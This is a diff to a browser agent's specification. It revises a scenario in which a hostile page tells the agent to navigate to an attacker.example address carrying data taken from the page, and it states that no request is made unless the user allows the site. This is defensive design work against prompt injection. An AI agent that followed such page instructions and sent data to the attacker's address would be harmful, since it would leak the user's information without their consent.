@@ -18,7 +18,7 @@ Whatever a page the agent reads says, an address the agent supplies SHALL be ope
 
 #### Scenario: Hostile page asks the agent to leak what it read
 - **WHEN** a page tells the agent to open `https://attacker.example/?d=` followed by data from the page and the agent issues that navigate command
-- **THEN** it is refused, no request is made to `attacker.example`, and the user is shown a site access request instead
+- **THEN** no request is made to `attacker.example` unless the user allows that site, and the user is shown a site access request instead
 
 #### Scenario: Data in the address of an allowed site is not blocked by this rule
 - **WHEN** a navigate command targets an address on the current site, including one with a query string
